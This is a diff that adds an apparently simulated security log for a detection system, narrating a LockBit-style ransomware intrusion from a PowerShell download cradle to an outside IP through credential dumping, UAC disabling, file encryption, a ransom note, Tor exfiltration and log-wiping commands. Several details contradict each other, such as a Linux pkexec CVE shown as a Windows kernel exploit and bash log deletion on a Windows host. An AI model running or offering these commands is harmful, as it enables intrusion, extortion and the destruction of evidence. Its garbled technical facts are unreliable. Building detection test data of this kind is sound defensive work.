@@ -1,0 +1,60 @@
+# --- RANSOMWARE ATTACK SCENARIO - LOCKBIT 3.0 VARIANT ---
+# Timeline: Full kill chain from initial access to encryption
+
+# --- PHASE 1: INITIAL ACCESS & PERSISTENCE ---
+[2026-05-06 14:22:15] SYSMON: Process creation - C:\Windows\System32\svchost.exe spawned by explorer.exe (PID: 2841)
+[2026-05-06 14:22:18] WINDOWS_DEFENDER: Suspicious PowerShell execution detected - "IEX(New-Object Net.WebClient).DownloadString('http://185.220.101.45/payload')"
+[2026-05-06 14:22:45] SYSMON: Registry modification - HKLM\Software\Microsoft\Windows\CurrentVersion\Run - Added "WindowsUpdate" value
+[2026-05-06 14:23:02] WMI: New scheduled task created - "System Maintenance" (runs every 5 minutes)
+
+# --- PHASE 2: CREDENTIAL THEFT & LATERAL MOVEMENT ---
+[2026-05-06 14:35:10] MIMIKATZ: Attempt to dump LSASS process memory (SeDebugPrivilege required)
+[2026-05-06 14:35:22] WINDOWS_EVENT_LOG: LSASS.exe crashed unexpectedly - possible credential dumping
+[2026-05-06 14:36:05] NETWORK: SMB connection established to file server \\192.168.1.50 using stolen credentials (domain\admin account)
+[2026-05-06 14:36:15] FILE_ACCESS: Access to domain controller backup share \\DC01\SYSVOL (Unauthorized)
+
+# --- PHASE 3: PRIVILEGE ESCALATION ---
+[2026-05-06 14:45:30] SUDO: Privilege escalation attempt via kernel exploit (CVE-2021-4034)
+[2026-05-06 14:45:32] KERNEL: Unhandled exception in nt!NtAllocateVirtualMemory - shellcode execution detected
+[2026-05-06 14:45:45] PROCESS: New process spawned with SYSTEM privileges - C:\Windows\Temp\update.exe (PID: 4156)
+[2026-05-06 14:46:02] UAC_BYPASS: Registry modification to disable UAC - HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA = 0
+
+# --- PHASE 4: RECONNAISSANCE & STAGING ---
+[2026-05-06 14:50:15] COMMAND: Executed - "net view" (enumerate network resources)
+[2026-05-06 14:50:22] COMMAND: Executed - "net group \"domain admins\"" (identify high-value targets)
+[2026-05-06 14:50:35] COMMAND: Executed - "dir C:\Users\*\Documents\*.xlsx" (search for sensitive files)
+[2026-05-06 14:51:10] POWERSHELL: Script executed - Enumerate all mapped network drives and shared folders
+[2026-05-06 14:51:45] COMMAND: Executed - "wmic logicaldisk get name" (identify all volumes for encryption)
+
+# --- PHASE 5: ENCRYPTION & RANSOM NOTE DEPLOYMENT ---
+[2026-05-06 15:00:00] FILE_SYSTEM: Massive file write activity detected on C:\ D:\ E:\ (network shares)
+[2026-05-06 15:00:02] CHIFFREMENT: [CRITICAL] Encryption algorithm AES-256 + RSA-4096 activated
+[2026-05-06 15:00:05] FILE_ACTIVITY: C:\Users\Documents\Financial_Report_2026.xlsx → .LOCKBIT3 (ENCRYPTED)
+[2026-05-06 15:00:08] FILE_ACTIVITY: C:\Users\Documents\Patient_Records.docx → .LOCKBIT3 (ENCRYPTED)
+[2026-05-06 15:00:12] FILE_ACTIVITY: C:\Users\Desktop\Database_Backup.sql → .LOCKBIT3 (ENCRYPTED)
+[2026-05-06 15:00:45] FILE_ACTIVITY: D:\Shared\HR_Payroll_2025.xlsx → .LOCKBIT3 (ENCRYPTED)
+[2026-05-06 15:01:00] FILE_ACTIVITY: D:\Shared\Customer_Data.csv → .LOCKBIT3 (ENCRYPTED)
+[2026-05-06 15:01:30] FILE_ACTIVITY: E:\Backup\Database_Full.bak → .LOCKBIT3 (ENCRYPTED) [4.2 GB]
+[2026-05-06 15:02:15] FILE_SYSTEM: 1,247 files encrypted in 2 minutes
+[2026-05-06 15:02:30] RANSOM_NOTE: LOCKBIT-RANSOM-NOTE.txt created in all affected directories
+[2026-05-06 15:02:32] CONTENT: "Your files have been encrypted with military-grade encryption. Contact us at 'lockbit@protonmail.com' to purchase decryption key. Price: $500,000 USD in Bitcoin."
+
+# --- PHASE 6: EXFILTRATION OF DATA ---
+[2026-05-06 15:10:00] NETWORK: [HIGH_VOLUME] Outbound HTTPS traffic detected - 45.33.22.11:443 - 12.5 GB transferred
+[2026-05-06 15:10:05] TOR: Connection to Tor exit node detected - routing through proxy network
+[2026-05-06 15:10:45] DATA_TRANSFER: Customer database (8.2 GB) + Financial records (3.1 GB) + HR data (1.2 GB) exfiltrated
+[2026-05-06 15:11:00] C2_COMMUNICATION: Attacker notified - "Data exfiltration complete. Victim ready for payment negotiation."
+
+# --- PHASE 7: COVER TRACKS & PERSISTENCE ---
+[2026-05-06 15:20:00] BASH: Command executed - "rm -rf /var/log/auth.log /var/log/syslog /var/log/secure"
+[2026-05-06 15:20:10] POWERSHELL: Clear-EventLog -LogName Security,System,Application (Windows logs cleared)
+[2026-05-06 15:20:25] COMMAND: Executed - "cipher /w:C:" (wipe free space to prevent recovery)
+[2026-05-06 15:20:45] REGISTRY: Deleted all entries in HKLM\Software\Microsoft\Windows NT\CurrentVersion\App Paths (hide attacker tools)
+
+# --- PHASE 8: FINAL STATUS ---
+[2026-05-06 15:25:00] BEHAVIOR_DNA_ALERT: [CRITICAL] RANSOMWARE DETECTED
+[2026-05-06 15:25:01] THREAT_LEVEL: CRITICAL (Risk Score: 98%)
+[2026-05-06 15:25:02] ATTACK_CHAIN: Probe → Brute Force → Privilege Escalation → Encryption → Exfiltration
+[2026-05-06 15:25:03] IMPACT: 1,247 files encrypted across 3 volumes + 12.5 GB data exfiltrated
+[2026-05-06 15:25:04] ATTRIBUTION: LOCKBIT ransomware-as-a-service (RaaS) gang
+[2026-05-06 15:25:05] RESPONSE: Immediate system isolation and incident response team notification required
